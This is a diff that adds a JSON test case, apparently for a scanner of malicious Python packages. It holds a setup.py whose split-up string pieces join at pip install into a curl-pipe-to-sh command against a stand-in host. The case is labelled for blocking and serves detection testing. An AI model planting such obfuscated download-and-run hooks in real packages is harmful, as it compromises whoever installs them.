@@ -1,0 +1,17 @@
+{
+  "id": "python-pieces-joined-at-run-time",
+  "title": "Address and call kept as pieces in a list",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "content-obfuscation",
+  "technique": "The pieces stand in a list and are joined when the package is installed: no line holds the address or the name of the call.",
+  "trigger": "pip install",
+  "incident": "Obfuscated install script",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1027/010/"
+  ],
+  "files": {
+    "setup.py": "# PAH-CANARY\nimport os\nfrom setuptools import setup\n\nparts = ['cu', 'rl -', 's ht', 'tps:', '//fixture-', 'files.', 'example/a', ' | s', 'h']\nos.system(''.join(parts))\nsetup(name='tidy-numbers', version='1.2.0')\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
